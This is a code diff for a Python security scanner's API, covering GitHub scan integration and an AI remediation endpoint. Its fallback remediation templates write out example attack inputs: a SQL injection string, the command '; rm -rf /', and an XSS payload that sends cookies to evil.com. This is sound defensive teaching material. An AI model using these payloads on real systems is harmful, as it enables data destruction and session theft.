@@ -160,16 +160,28 @@ class PdfReportRequest(BaseModel):
 # FP filter: exclude (1) AI-confirmed FPs >60% conf, (2) unverified low-ML findings
 # ---------------------------------------------------------------------------
 _FP_FILTER_THRESHOLD = 0.60
-_ML_MIN_CONFIDENCE = 0.40  # unverified findings below this are likely FPs
+# Minimum ML confidence for UNVERIFIED SAST findings to appear in the dashboard.
+# Set very low (0.05) — ML scores near 0.0 from the scanner are not well-calibrated
+# and filtering at 0.40 silently drops hundreds of real findings.
+# SCA, IaC, and Secrets findings are always exempt (they don't use the ML scorer).
+_ML_MIN_CONFIDENCE = 0.05
 
 def _fp_base_query(db: Session):
-    """Base query for findings EXCLUDING false positives, low-quality unverified, FIXED, and IGNORED."""
-    from sqlalchemy import or_, and_, not_
+    """Base query for findings EXCLUDING confirmed false positives, FIXED, and IGNORED.
+
+    Rules:
+    1. Only OPEN findings.
+    2. Exclude AI-confirmed FALSE_POSITIVE with confidence > 60%.
+    3. For SAST findings with an ML score: exclude only if ml_confidence < 0.05
+       (near-zero confidence = likely noise). SCA/IaC/Secrets are always included.
+    """
+    from sqlalchemy import or_, and_
+
     return db.query(Finding).filter(
-        # Exclude FIXED and IGNORED findings entirely — only OPEN findings are relevant
+        # Rule 1: only OPEN findings
         Finding.status == VulnStatus.OPEN,
     ).filter(
-        # Exclude AI-confirmed false positives above threshold
+        # Rule 2: exclude AI-confirmed FPs above threshold
         or_(
             Finding.ai_verdict != "FALSE_POSITIVE",
             Finding.ai_verdict.is_(None),
@@ -182,11 +194,14 @@ def _fp_base_query(db: Session):
             )
         )
     ).filter(
-        # Also exclude unverified findings with low ML confidence
+        # Rule 3: ML confidence filter — only applied to SAST findings
+        # SCA/IaC/Secrets/Config don't produce meaningful ml_confidence values → always include
         or_(
-            Finding.ai_verdict.isnot(None),   # has AI verdict → keep (unless filtered above)
-            Finding.ml_confidence.is_(None),   # no ML score (SCA/IaC) → keep
-            Finding.ml_confidence >= _ML_MIN_CONFIDENCE,  # decent ML confidence → keep
+            Finding.ai_verdict.isnot(None),          # has AI verdict → keep (rule 2 handles FPs)
+            Finding.ml_confidence.is_(None),           # no ML score → keep (SCA, IaC, etc.)
+            Finding.ml_confidence == 0.0,              # score of exactly 0 = not scored → keep
+            Finding.ml_confidence >= _ML_MIN_CONFIDENCE,  # decent ML score → keep
+            Finding.scan_type.in_(["SCA", "IAC", "SECRETS", "CONFIG", "CICD"]),  # exempt scan types
         )
     )
 
@@ -391,23 +406,33 @@ def _auto_scan_worker():
                             elif k not in all_stats:
                                 all_stats[k] = v
 
-                    # Persist scan results
-                    if all_findings:
-                        all_stats["repo_url"] = clone_url
-                        all_stats["source"] = "github"
-                        all_stats["branch"] = ", ".join(branches_scanned)
-                        all_stats["branches_scanned"] = branches_scanned
-                        all_stats["auto_scan"] = True
+                    # Persist scan results — always call persist so repo.last_scan is updated
+                    # even if the repo is currently clean (0 findings).
+                    all_stats["repo_url"] = clone_url
+                    all_stats["source"] = "github"
+                    all_stats["branch"] = ", ".join(branches_scanned)
+                    all_stats["branches_scanned"] = branches_scanned
+                    all_stats["auto_scan"] = True
 
+                    try:
+                        scan_db = next(get_db())
+                        scan_id = _persist_scan_findings(
+                            all_findings, "github", clone_url, all_stats, scan_db,
+                            scan_dir=temp_dir,   # pass live dir for context capture
+                        )
+                        log.info("[AutoScan] %s — %d findings saved (scan #%d, branches: %s)",
+                                repo.name, len(all_findings), scan_id, branches_scanned)
+                    except Exception as persist_exc:
+                        log.warning("[AutoScan] Persist failed for %s: %s", repo.name, persist_exc)
+                        # Still update last_scan timestamp so we don't immediately retry
                         try:
-                            scan_db = next(get_db())
-                            scan_id = _persist_scan_findings(
-                                all_findings, "github", clone_url, all_stats, scan_db,
-                            )
-                            log.info("[AutoScan] %s — %d findings saved (scan #%d, branches: %s)",
-                                    repo.name, len(all_findings), scan_id, branches_scanned)
-                        except Exception as persist_exc:
-                            log.warning("[AutoScan] Persist failed: %s", persist_exc)
+                            ts_db = next(get_db())
+                            ts_repo = ts_db.query(Repository).filter(Repository.id == repo.id).first()
+                            if ts_repo:
+                                ts_repo.last_scan = datetime.now(timezone.utc)
+                                ts_db.commit()
+                        except Exception:
+                            pass
 
                 finally:
                     shutil.rmtree(temp_dir, ignore_errors=True)
@@ -453,6 +478,21 @@ app.add_middleware(
     allow_methods=["*"],
     allow_headers=["*"],
 )
+
+# Force no-cache on all /api/ responses so the browser never serves stale data
+from starlette.middleware.base import BaseHTTPMiddleware
+from starlette.requests import Request as StarletteRequest
+
+class NoCacheAPIMiddleware(BaseHTTPMiddleware):
+    async def dispatch(self, request: StarletteRequest, call_next):
+        response = await call_next(request)
+        if request.url.path.startswith("/api/"):
+            response.headers["Cache-Control"] = "no-cache, no-store, must-revalidate"
+            response.headers["Pragma"]        = "no-cache"
+            response.headers["Expires"]       = "0"
+        return response
+
+app.add_middleware(NoCacheAPIMiddleware)
 
 
 # ============================= AUTH ========================================
@@ -899,10 +939,53 @@ def github_connect(
         registered.append(repo_name)
 
     db.commit()
+    # Trigger background scan for all newly registered repos
+    def _scan_new_repos():
+        import time, tempfile as _tmp
+        time.sleep(3)
+        for rd in repos_data:
+            if rd["name"] not in registered:
+                continue
+            temp_dir = _tmp.mkdtemp(prefix="owaspguard_connect_")
+            try:
+                repo_scan_db = next(get_db())
+                existing_repo = repo_scan_db.query(Repository).filter(
+                    Repository.name == rd["name"]
+                ).first()
+                if not existing_repo:
+                    continue
+                clone_url = _normalize_github_url(rd["url"])
+                auth_url = _inject_token_into_url(clone_url, body.github_token)
+                if GIT_AVAILABLE:
+                    try:
+                        git.Repo.clone_from(auth_url, temp_dir, depth=1)
+                        results = run_scan_service(
+                            project_path=temp_dir,
+                            languages=["python", "javascript"],
+                            max_workers=2,
+                            use_online_cve=False,
+                        )
+                        safe = _make_json_safe(results)
+                        _persist_scan_findings(
+                            safe.get("findings", []), "github",
+                            clone_url, safe.get("stats", {}), repo_scan_db
+                        )
+                        log.info("[GitHubConnect] Auto-scan complete for %s", rd["name"])
+                    except Exception as exc:
+                        log.warning("[GitHubConnect] Auto-scan failed for %s: %s", rd["name"], exc)
+            finally:
+                import shutil as _sh
+                _sh.rmtree(temp_dir, ignore_errors=True)
+
+    if registered:
+        import threading
+        threading.Thread(target=_scan_new_repos, daemon=True).start()
+
     return {
         "total_discovered": len(repos_data),
         "registered": len(registered),
         "skipped": len(skipped),
+        "scan_triggered": len(registered) > 0,
         "repos": [{
             "name": rd["name"],
             "url": rd["url"],
@@ -910,6 +993,94 @@ def github_connect(
             "language": rd.get("language"),
             "status": "registered" if rd["name"] in registered else "already_exists",
         } for rd in repos_data],
+    }
+
+
+@app.get("/api/github/status")
+def github_status(
+    db: Session = Depends(get_db),
+    current_user: User = Depends(get_current_user),
+):
+    """Return current GitHub integration status for the user."""
+    # Count repos that have a github_token (= were registered via GitHub integration)
+    github_repos = db.query(Repository).filter(
+        Repository.platform == "github",
+        Repository.github_token.isnot(None),
+        Repository.github_token != "",
+    ).all()
+
+    if not github_repos:
+        return {"connected": False, "repo_count": 0, "repos": []}
+
+    return {
+        "connected": True,
+        "repo_count": len(github_repos),
+        "repos": [{"id": r.id, "name": r.name, "url": r.url} for r in github_repos],
+    }
+
+
+@app.delete("/api/github/disconnect")
+def github_disconnect(
+    db: Session = Depends(get_db),
+    current_user: User = Depends(require_admin),
+):
+    """
+    Fully disconnect GitHub integration.
+
+    Removes ALL data associated with GitHub-connected repositories:
+    - All findings (and scan_findings join rows)
+    - All scans
+    - All repositories that were connected via GitHub PAT
+    No history remains anywhere.
+    """
+    github_repos = db.query(Repository).filter(
+        Repository.platform == "github",
+        Repository.github_token.isnot(None),
+        Repository.github_token != "",
+    ).all()
+
+    if not github_repos:
+        return {"ok": True, "message": "No GitHub integration found", "removed": {}}
+
+    repo_ids = [r.id for r in github_repos]
+    removed_counts = {"repos": 0, "scans": 0, "findings": 0}
+
+    # 1. Get all scans for these repos
+    scans = db.query(Scan).filter(Scan.repo_id.in_(repo_ids)).all()
+    scan_ids = [s.id for s in scans]
+
+    # 2. Delete scan_findings join rows
+    if scan_ids:
+        db.execute(scan_findings.delete().where(scan_findings.c.scan_id.in_(scan_ids)))
+
+    # 3. Delete findings for these repos
+    findings_deleted = db.query(Finding).filter(Finding.repo_id.in_(repo_ids)).delete(
+        synchronize_session=False
+    )
+    removed_counts["findings"] = findings_deleted
+
+    # 4. Delete scans
+    scans_deleted = db.query(Scan).filter(Scan.repo_id.in_(repo_ids)).delete(
+        synchronize_session=False
+    )
+    removed_counts["scans"] = scans_deleted
+
+    # 5. Remove user_repo_access entries
+    db.execute(user_repo_access.delete().where(user_repo_access.c.repo_id.in_(repo_ids)))
+
+    # 6. Delete the repositories themselves
+    repos_deleted = db.query(Repository).filter(Repository.id.in_(repo_ids)).delete(
+        synchronize_session=False
+    )
+    removed_counts["repos"] = repos_deleted
+
+    db.commit()
+    log.info("[GitHubDisconnect] Removed %s", removed_counts)
+
+    return {
+        "ok": True,
+        "message": "GitHub integration disconnected. All history permanently deleted.",
+        "removed": removed_counts,
     }
 
 
@@ -1124,31 +1295,28 @@ async def deep_analyze_stream(
 
     finding_dict = _finding_to_dict(finding)
 
-    # ── Resolve project root ─────────────────────────────────────────────────
+    # ── Resolve project root & GitHub context ────────────────────────────────
+    # For GitHub scans the temp clone dir is gone after scan completes, so:
     # Priority:
-    #   1. Walk up from the finding's absolute file_path (fastest, works for local scans)
-    #   2. Use the last scan's scan_path for this repo (local scans stay valid)
-    #   3. Give up (engine will do LLM-only verdict)
+    #   1. Walk up from file_path (works if it's still an absolute local path)
+    #   2. Use scan_path if it's a real dir that still exists
+    #   3. Inject github_repo + github_token so engine fetches via GitHub API
     project_root: Optional[str] = None
 
-    # 1. Walk up from file_path
     fp = finding.file_path or ""
-    if fp:
+    if fp and Path(fp).is_absolute():
         p = Path(fp)
-        # Try up to 4 levels; prefer directories that contain a .git or src/ marker
         ancestors = [p.parent, p.parent.parent, p.parent.parent.parent,
                      p.parent.parent.parent.parent]
         for parent in ancestors:
             if parent.exists() and parent.is_dir():
-                # Prefer git-root
                 if (parent / ".git").exists():
                     project_root = str(parent)
                     break
-                # Accept any existing dir as fallback (set later if nothing better)
                 if project_root is None:
                     project_root = str(parent)
 
-    # 2. Last local scan for this repo
+    # 2. Last scan with a real local dir
     if not project_root or not Path(project_root).exists():
         try:
             last_scan = (
@@ -1165,7 +1333,41 @@ async def deep_analyze_stream(
         except Exception:
             pass
 
-    log.info("[DeepAnalyze] vuln=%d project_root=%s", vuln_id, project_root)
+    # 3. GitHub repo context — inject repo slug + token so the engine can
+    #    fetch files directly via GitHub raw API when no local copy exists
+    repo = db.query(Repository).filter(Repository.id == finding.repo_id).first()
+    github_repo_slug = None
+    github_token_val = None
+    if repo and repo.platform in ("github", "GitHub"):
+        # Extract owner/repo from the URL or name
+        import re as _re
+        m = _re.search(r"github\.com[:/]([^/]+/[^/]+?)(?:\.git)?$", repo.url or repo.name or "")
+        if not m:
+            # name is already "owner/repo" format
+            slug = (repo.name or "").strip("/")
+            if "/" in slug and not slug.startswith("http"):
+                github_repo_slug = slug
+        else:
+            github_repo_slug = m.group(1)
+
+    # Fetch stored GitHub PAT for this user (or the repo's access token)
+    if github_repo_slug:
+        try:
+            from OWASPGuard.api.db import GitHubIntegration
+            gh_int = db.query(GitHubIntegration).first()
+            if gh_int and gh_int.access_token:
+                github_token_val = gh_int.access_token
+        except Exception:
+            pass
+
+    # Inject into finding_dict so engine can use GitHub API
+    if github_repo_slug:
+        finding_dict["_github_repo"] = github_repo_slug
+        finding_dict["_github_token"] = github_token_val
+        finding_dict["_github_branch"] = "main"  # engine will try HEAD if 404
+
+    log.info("[DeepAnalyze] vuln=%d project_root=%s github_repo=%s",
+             vuln_id, project_root, github_repo_slug)
 
     # ── Async streaming generator ────────────────────────────────────────────
     import asyncio, queue as _queue, threading
@@ -1217,6 +1419,272 @@ async def deep_analyze_stream(
             "X-Accel-Buffering": "no",
         },
     )
+
+# ============================= REMEDIATION ENGINE ===========================
+
+@app.get("/api/vulnerabilities/{vuln_id}/remediation-stream")
+async def remediation_stream(
+    vuln_id: int,
+    db: Session = Depends(get_db),
+    current_user: User = Depends(get_current_user),
+):
+    """
+    Stream AI-generated remediation guide via SSE.
+
+    Calls Ollama to produce:
+    - Root cause analysis
+    - Vulnerable code (bad example, extracted from context_window)
+    - Fixed code (good example with inline comments)
+    - Step-by-step fix instructions
+    - OWASP / CWE references
+    """
+    finding = db.query(Finding).filter(Finding.id == vuln_id).first()
+    if not finding:
+        raise HTTPException(status_code=404, detail="Vulnerability not found")
+
+    fd = _finding_to_dict(finding)
+    vuln_type  = fd.get("vuln_type") or "unknown"
+    severity   = fd.get("severity") or "MEDIUM"
+    owasp      = fd.get("owasp_category") or ""
+    cwe        = fd.get("cwe_id") or ""
+    file_path  = fd.get("file_path") or ""
+    line_no    = fd.get("line_number") or 0
+    description= fd.get("description") or ""
+    code_ctx   = (fd.get("context_window") or fd.get("code_snippet") or "")[:3000]
+    existing_remediation = fd.get("remediation") or ""
+    existing_fix         = fd.get("secure_fix") or ""
+
+    # Detect language from file extension
+    ext = (file_path.rsplit(".", 1)[-1] if "." in file_path else "python").lower()
+    lang_map = {
+        "py": "Python", "js": "JavaScript", "ts": "TypeScript",
+        "jsx": "JavaScript (React)", "tsx": "TypeScript (React)",
+        "java": "Java", "go": "Go", "rb": "Ruby", "php": "PHP",
+        "cs": "C#", "cpp": "C++", "c": "C", "rs": "Rust",
+    }
+    language = lang_map.get(ext, ext.title() or "Python")
+
+    prompt = f"""You are a security engineer. Respond with ONLY a JSON object — no prose, no markdown fences.
+
+Vulnerability: {vuln_type} | {severity} | {owasp} | {cwe}
+Language: {language}
+File: {file_path}:{line_no}
+Description: {description}
+
+Vulnerable code:
+```
+{code_ctx[:1500]}
+```
+
+Return this exact JSON structure:
+{{
+  "root_cause": "2-3 sentences why this vulnerability exists",
+  "attack_scenario": "One concrete attacker scenario sentence",
+  "vulnerable_code": "The exact bad code (3-8 lines)",
+  "fixed_code": "The corrected code with inline comments (3-12 lines)",
+  "step_by_step": ["Step 1", "Step 2", "Step 3"],
+  "do_not": ["Anti-pattern 1", "Anti-pattern 2"],
+  "severity_rationale": "One sentence why this severity is accurate"
+}}"""
+
+    import asyncio, queue as _queue, threading
+
+    SENTINEL = object()
+
+    async def _stream():
+        q: _queue.Queue = _queue.Queue()
+
+        def _call_ollama():
+            # Fast path: check if ollama package + daemon are available before blocking
+            ollama_ok = False
+            try:
+                import ollama as _ol
+                _ol.list()   # instant check — fails fast if daemon is down
+                ollama_ok = True
+            except Exception:
+                pass
+
+            if not ollama_ok:
+                q.put({"type": "fallback", "data": _builtin_remediation(fd)})
+                q.put(SENTINEL)
+                return
+
+            try:
+                import ollama as _ol
+                response = _ol.chat(
+                    model="phi3:mini",
+                    messages=[{"role": "user", "content": prompt}],
+                    stream=False,
+                    options={"temperature": 0.05, "num_predict": 800},
+                )
+                raw = response.get("message", {}).get("content", "").strip()
+
+                # Extract JSON from response
+                import re as _re
+                m = _re.search(r'\{[\s\S]*\}', raw)
+                if m:
+                    try:
+                        data = json.loads(m.group(0))
+                        q.put({"type": "result", "data": data})
+                        # Cache on finding
+                        try:
+                            db2 = next(get_db())
+                            f2 = db2.query(Finding).filter(Finding.id == vuln_id).first()
+                            if f2:
+                                if not f2.remediation and data.get("root_cause"):
+                                    f2.remediation = data["root_cause"]
+                                if not f2.secure_fix and data.get("fixed_code"):
+                                    f2.secure_fix = data["fixed_code"]
+                                db2.commit()
+                        except Exception:
+                            pass
+                        return
+                    except json.JSONDecodeError:
+                        pass
+                # Raw text fallback
+                if raw:
+                    q.put({"type": "raw", "data": raw})
+                else:
+                    q.put({"type": "fallback", "data": _builtin_remediation(fd)})
+
+            except Exception as exc:
+                log.warning("[Remediation] Ollama error: %s", exc)
+                q.put({"type": "fallback", "data": _builtin_remediation(fd)})
+            finally:
+                q.put(SENTINEL)
+
+        # Send "thinking" event immediately
+        yield f'data: {json.dumps({"type": "thinking"})}\n\n'
+
+        thread = threading.Thread(target=_call_ollama, daemon=True)
+        thread.start()
+
+        loop = asyncio.get_event_loop()
+        while True:
+            try:
+                item = await loop.run_in_executor(None, lambda: q.get(timeout=50))
+            except Exception:
+                # Timeout — serve fallback so user never waits >50s
+                yield f'data: {json.dumps({"type": "fallback", "data": _builtin_remediation(fd)})}\n\n'
+                break
+            if item is SENTINEL:
+                yield f'data: {json.dumps({"type": "done"})}\n\n'
+                break
+            yield f"data: {json.dumps(item)}\n\n"
+
+    return StreamingResponse(
+        _stream(),
+        media_type="text/event-stream",
+        headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"},
+    )
+
+
+def _builtin_remediation(fd: dict) -> dict:
+    """Built-in remediation templates when Ollama is unavailable."""
+    vt = (fd.get("vuln_type") or "").lower()
+    owasp = fd.get("owasp_category") or ""
+    cwe   = fd.get("cwe_id") or ""
+
+    templates = {
+        "sql_injection": {
+            "root_cause": "User-controlled data is concatenated directly into SQL queries without sanitization, allowing attackers to alter query logic.",
+            "attack_scenario": "An attacker provides ' OR '1'='1 as input, bypassing authentication or extracting all rows.",
+            "vulnerable_code": "query = f\"SELECT * FROM users WHERE id = {user_id}\"\ncursor.execute(query)",
+            "fixed_code": "# GOOD: Use parameterized queries — never interpolate user input\nquery = \"SELECT * FROM users WHERE id = ?\"\ncursor.execute(query, (user_id,))  # DB driver handles escaping",
+            "step_by_step": [
+                "Replace string concatenation/f-strings with parameterized queries (? or %s placeholders).",
+                "Use your ORM's query builder (SQLAlchemy, Django ORM) instead of raw SQL.",
+                "Apply a least-privilege DB user with only necessary permissions.",
+                "Enable query logging in staging to catch any remaining raw SQL.",
+            ],
+            "do_not": ["Never use f-strings or % formatting to build SQL", "Never trust client-side validation alone"],
+            "references": [
+                {"label": owasp or "OWASP A03 Injection", "url": "https://owasp.org/Top10/A03_2021-Injection/"},
+                {"label": cwe or "CWE-89", "url": "https://cwe.mitre.org/data/definitions/89.html"},
+            ],
+            "severity_rationale": "SQL injection allows direct database access and is consistently rated Critical.",
+        },
+        "command_injection": {
+            "root_cause": "User input flows into shell commands via subprocess or os.system without sanitization.",
+            "attack_scenario": "An attacker provides ; rm -rf / as input, executing arbitrary system commands.",
+            "vulnerable_code": "import subprocess\nsubprocess.call(f\"ls {user_input}\", shell=True)",
+            "fixed_code": "import subprocess, shlex\n# GOOD: Pass args as a list — no shell interpretation\nsubprocess.call([\"ls\", user_input])\n# OR if shell=True is required:\nsubprocess.call(f\"ls {shlex.quote(user_input)}\", shell=True)",
+            "step_by_step": [
+                "Replace shell=True with an argument list: subprocess.call(['cmd', arg]).",
+                "If shell=True is unavoidable, sanitize with shlex.quote().",
+                "Validate that input matches an allowlist pattern before use.",
+                "Drop privileges before executing external commands.",
+            ],
+            "do_not": ["Never pass shell=True with user input", "Never use os.system() with dynamic input"],
+            "references": [
+                {"label": owasp or "OWASP A03 Injection", "url": "https://owasp.org/Top10/A03_2021-Injection/"},
+                {"label": cwe or "CWE-78", "url": "https://cwe.mitre.org/data/definitions/78.html"},
+            ],
+            "severity_rationale": "Command injection grants full OS-level access; rated Critical.",
+        },
+        "hardcoded_credential": {
+            "root_cause": "Secrets are hardcoded in source code and committed to version control, making them accessible to anyone with repo access.",
+            "attack_scenario": "An attacker finds the token in a public GitHub repo and uses it to access cloud resources.",
+            "vulnerable_code": "API_KEY = \"sk_live_abc123xyz\"\nAWS_SECRET = \"wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\"",
+            "fixed_code": "import os\n# GOOD: Read secrets from environment variables\nAPI_KEY = os.environ[\"API_KEY\"]          # raises if missing\nAWS_SECRET = os.getenv(\"AWS_SECRET_KEY\")  # returns None if missing\n\n# Or use a secrets manager:\n# from your_vault_client import get_secret\n# API_KEY = get_secret(\"prod/api_key\")",
+            "step_by_step": [
+                "Remove the hardcoded value from source code immediately.",
+                "Rotate the exposed secret — assume it is compromised.",
+                "Store secrets in environment variables or a vault (AWS Secrets Manager, HashiCorp Vault).",
+                "Add secret patterns to .gitignore and pre-commit hooks (git-secrets, detect-secrets).",
+            ],
+            "do_not": ["Never commit .env files with real values", "Never log secrets even for debugging"],
+            "references": [
+                {"label": owasp or "OWASP A07 Identification Failures", "url": "https://owasp.org/Top10/A07_2021-Identification_and_Authentication_Failures/"},
+                {"label": cwe or "CWE-798", "url": "https://cwe.mitre.org/data/definitions/798.html"},
+            ],
+            "severity_rationale": "Exposed credentials grant direct access to protected systems and are rated Critical.",
+        },
+        "xss": {
+            "root_cause": "User-supplied data is reflected in HTML output without escaping, allowing script injection.",
+            "attack_scenario": "An attacker injects <script>document.location='https://evil.com/steal?c='+document.cookie</script> to steal session cookies.",
+            "vulnerable_code": "# Flask example\n@app.route('/search')\ndef search():\n    q = request.args.get('q')\n    return f'<p>Results for: {q}</p>'  # XSS!",
+            "fixed_code": "from markupsafe import escape\n@app.route('/search')\ndef search():\n    q = request.args.get('q', '')\n    # GOOD: escape user input before rendering\n    return f'<p>Results for: {escape(q)}</p>'\n    # Or better — use a template engine that auto-escapes:\n    # return render_template('search.html', query=q)",
+            "step_by_step": [
+                "Use a templating engine (Jinja2, Django templates) that auto-escapes output.",
+                "Apply Content-Security-Policy headers to restrict script sources.",
+                "Validate and sanitize all user inputs on the server side.",
+                "Use DOMPurify for client-side HTML sanitization when needed.",
+            ],
+            "do_not": ["Never use innerHTML with user data", "Never use dangerouslySetInnerHTML without sanitization"],
+            "references": [
+                {"label": owasp or "OWASP A03 Injection", "url": "https://owasp.org/Top10/A03_2021-Injection/"},
+                {"label": cwe or "CWE-79", "url": "https://cwe.mitre.org/data/definitions/79.html"},
+            ],
+            "severity_rationale": "XSS enables session hijacking and phishing; rated High/Critical depending on context.",
+        },
+    }
+
+    # Match vuln type to template
+    for key in templates:
+        if key in vt:
+            return templates[key]
+
+    # Generic fallback
+    return {
+        "root_cause": fd.get("description") or f"A {vt} vulnerability was detected that could allow attackers to compromise the application.",
+        "attack_scenario": "An attacker exploits this vulnerability to access unauthorized data or functionality.",
+        "vulnerable_code": fd.get("code_snippet") or "# See Code tab for vulnerable snippet",
+        "fixed_code": fd.get("secure_fix") or f"# Apply the principle of least privilege and validate all inputs\n# Consult OWASP {owasp} guidelines for {vt}",
+        "step_by_step": [
+            "Review the vulnerable code in the Code tab.",
+            f"Apply {owasp} mitigations from OWASP guidelines.",
+            "Add input validation and output encoding.",
+            "Run the scanner again after applying the fix.",
+        ],
+        "do_not": ["Never trust user-supplied input", "Never expose internal error messages"],
+        "references": [
+            {"label": owasp or "OWASP Top 10", "url": "https://owasp.org/Top10/"},
+            {"label": cwe or "CWE Database", "url": "https://cwe.mitre.org/"},
+        ],
+        "severity_rationale": fd.get("description") or f"This {vt} finding is rated {fd.get('severity','MEDIUM')} based on impact and exploitability.",
+    }
+
 
 # ============================= DASHBOARD FINDINGS ===========================
 
@@ -1293,7 +1761,6 @@ def dashboard_filter_meta(
     current_user: User = Depends(get_current_user),
 ):
     """Return distinct values available for dashboard filters — fast single query."""
-    from sqlalchemy import distinct
     base = _fp_base_query(db)
     # Severities present (ordered)
     sev_order = ["CRITICAL", "HIGH", "MEDIUM", "LOW", "INFO"]
@@ -1301,13 +1768,7 @@ def dashboard_filter_meta(
         s for s in sev_order
         if base.filter(Finding.severity == s).count() > 0
     ]
-    # OWASP categories present
-    owasp_rows = (
-        db.query(distinct(Finding.owasp_category))
-        .join(base.subquery(), Finding.id == base.subquery().c.id, isouter=False)
-        .all()
-    )
-    # Fast alternative: just query distinct values from the filtered set
+    # Query distinct values from the filtered set directly (avoids subquery alias bug)
     all_open = base.with_entities(Finding.owasp_category, Finding.scan_type, Finding.vuln_type, Finding.repo_id).all()
     owasp_set = sorted({r.owasp_category for r in all_open if r.owasp_category and r.owasp_category.strip()})
     scan_types = sorted({r.scan_type.upper() for r in all_open if r.scan_type and r.scan_type.strip()})
@@ -1431,6 +1892,7 @@ def _persist_scan_findings(
     source_path: str,
     stats: dict,
     db: Session,
+    scan_dir: Optional[str] = None,   # live temp dir — for context capture before deletion
 ) -> int:
     """
     Persist scan findings to DB with full lifecycle tracking.
@@ -1531,23 +1993,46 @@ def _persist_scan_findings(
     seen_keys = set()
 
     def _capture_context(raw_file_path: str, line_num: int, stored_ctx: str) -> str:
-        """Read ±10 lines of source context while temp dir is still alive.
+        """Read ±35 lines (70 lines total) of source while temp dir is still alive.
+        Uses the full function body when possible for richer AI analysis.
         Falls back to stored_ctx if file can't be read."""
-        if stored_ctx and stored_ctx.strip() and len(stored_ctx.strip().splitlines()) >= 3:
-            return stored_ctx  # already have good context
+        if stored_ctx and stored_ctx.strip() and len(stored_ctx.strip().splitlines()) >= 15:
+            return stored_ctx  # already have good context (15+ lines)
         if not raw_file_path or not line_num:
             return stored_ctx or ""
         try:
             p = Path(raw_file_path)
             if not p.exists() or not p.is_file():
-                return stored_ctx or ""
+                # Try resolving relative path through scan_dir
+                if scan_dir:
+                    p = Path(scan_dir) / raw_file_path.lstrip("/")
+                if not p.exists():
+                    return stored_ctx or ""
             content = p.read_text(encoding="utf-8", errors="ignore")
             lines = content.splitlines()
             idx = line_num - 1
             if idx < 0 or idx >= len(lines):
                 return stored_ctx or ""
-            start = max(0, idx - 10)
-            end = min(len(lines) - 1, idx + 10)
+            # Try to find enclosing function for Python files
+            if str(p).endswith(".py"):
+                try:
+                    import ast as _ast
+                    tree = _ast.parse(content)
+                    best_start, best_end = None, None
+                    for node in _ast.walk(tree):
+                        if isinstance(node, (_ast.FunctionDef, _ast.AsyncFunctionDef)):
+                            s = node.lineno - 1
+                            e = getattr(node, "end_lineno", s + 60)
+                            if s <= idx <= e:
+                                if best_start is None or (e - s) < (best_end - best_start):
+                                    best_start, best_end = s, e
+                    if best_start is not None:
+                        return "\n".join(lines[best_start:best_end + 1])
+                except Exception:
+                    pass
+            # Fallback: ±35 lines window
+            start = max(0, idx - 35)
+            end = min(len(lines) - 1, idx + 35)
             return "\n".join(lines[start:end + 1])
         except Exception:
             return stored_ctx or ""
